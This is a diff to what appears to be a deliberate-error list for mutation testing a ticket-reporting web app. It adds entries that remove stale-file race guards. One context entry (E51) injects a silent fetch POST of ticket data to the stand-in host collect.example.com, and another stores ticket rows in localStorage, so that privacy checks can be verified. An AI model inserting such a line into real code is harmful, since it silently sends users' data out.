@@ -37,6 +37,8 @@ breaks('S26', 'survey', 'Outlook gets semicolons', DRAFT, "app === 'gmail' ? ', 
 breaks('S27', 'survey', 'Arial on every text of the email', DRAFT, '<p style="margin:0 0 14px 0;${F}font-size:14px;', '<p style="margin:0 0 14px 0;font-size:14px;');
 breaks('S28', 'browser:survey-recipients', 'the question before the draft names the day', APP, "...row('Resolved on',scope.day),");
 breaks('S32', 'browser:survey-recipients', 'the question that is open keeps its answer', APP, "$('sendDialog').addEventListener('close',()=>{if(!$('sendDialog').open)pendingCompose=null;});", "$('sendDialog').addEventListener('close',()=>{pendingCompose=null;});");
+breaks('S33', 'browser:unified', 'a file chosen while an older one is read stays', APP, "  sig=await contentSig(buffer,file);\n  if(version!==versions[kind])return;\n", "  sig=await contentSig(buffer,file);\n");
+breaks('S34', 'browser:unified', 'a file chosen while an older one is read stays: while it is opened', APP, "  buffer=await file.arrayBuffer();\n  if(version!==versions[kind])return;\n", "  buffer=await file.arrayBuffer();\n");
 breaks('S29', 'browser:survey-recipients', 'a list too long for a link is copied', APP, 'const copying=g.bccInUrl?null:copyText(bccText(g.recipients,kind));', 'const copying=g.bccInUrl?null:Promise.resolve();');
 breaks('S30', 'browser:unified', 'an open question closes when a new file is on its way', APP, ' cancelPendingSend(); // CX-14: a new file is on its way', ' // CX-14: a new file is on its way');
 breaks('S31', 'browser:survey', 'the number of undecided tickets is said', APP, 'const n=results.filter(r=>!decisions.has(r.id)).length;', "const n=results.filter(r=>!decisions.has(r.id)&&r.status==='Ambiguous').length;");
@@ -110,6 +112,7 @@ breaks('W47', 'browser:whatsapp-setup', 'Feedback numbers in the image', IMAGE, 
 breaks('W48', 'browser:whatsapp-setup', 'Report date in the image', IMAGE, 'Report Date: {formatDateKey(reportDate)}', `Report Date: {formatDateKey(filters.startDate || '')}`);
 breaks('W49', 'browser:whatsapp-setup', 'Pending total above the breakdown', IMAGE, 'pendingTotal={metrics.summaryBuckets[team].pending}', 'pendingTotal={metrics.pendingBreakdown[team].pending}');
 breaks('W50', 'browser:whatsapp-setup', 'unreadable dates are "items to review", not "Validation clear"', WHATSAPP, 'validation.blankAssigneeCount + validation.invalidDateCount +', 'validation.blankAssigneeCount +');
+breaks('W57', 'browser:unified', 'A file chosen while an older one is read stays', WHATSAPP, "      const [next, sig] = await Promise.all([parseWorkbookFile(file), fileSignature(file)])\n      if (seq !== importSeq.current) return\n", "      const [next, sig] = await Promise.all([parseWorkbookFile(file), fileSignature(file)])\n");
 breaks('W51', 'browser:interface', 'A file chosen while the sample is loading stays', WHATSAPP, "      const next = await parseWorkbookFile(file)\n      if (seq !== importSeq.current) return\n", "      const next = await parseWorkbookFile(file)\n");
 breaks('W52', 'browser:whatsapp-setup', 'Warn when no ticket was submitted or resolved today', WHATSAPP, `hasActivityOn(tickets, today) ? ''`, `tickets.length ? ''`);
 breaks('W53', 'browser:whatsapp-setup', 'A file that cannot be read is named above the old report', WHATSAPP, "      setFailed({ name: file.name, reason })\n");
@@ -169,6 +172,7 @@ breaks('E49', 'browser:email-scope', 'Tickets in groups that are not ticked are 
 breaks('E50', 'browser:unified', 'No ticket rows in storage', EMAIL, ' state.tickets=normalizeTickets(rows,state.mapping);', ` state.tickets=normalizeTickets(rows,state.mapping);localStorage.setItem('last-rows',JSON.stringify(rows.slice(0,5)));`);
 breaks('E52', 'browser:outstanding', 'the copy has the report as plain text too', EMAIL, "'text/plain':new Blob([plain],", "'text/plain':new Blob([''],");
 breaks('E53', 'email', 'without proof of another order the day comes first', CORE, "export function dateOnly(value,order='dmy')", "export function dateOnly(value,order='mdy')");
+breaks('E54', 'browser:unified', 'a file chosen while an older one is read stays', EMAIL, ' const sig=await contentSig(file);if(seq!==importSeq)return;', ' const sig=await contentSig(file);');
 breaks('E51', 'browser:unified', 'No outside request', EMAIL, ' state.tickets=normalizeTickets(rows,state.mapping);', ` state.tickets=normalizeTickets(rows,state.mapping);void fetch('https://collect.example.com/',{method:'POST',body:JSON.stringify(rows[0]||{})}).catch(()=>{});`);
 
 export const DELIBERATE_ERRORS = list;
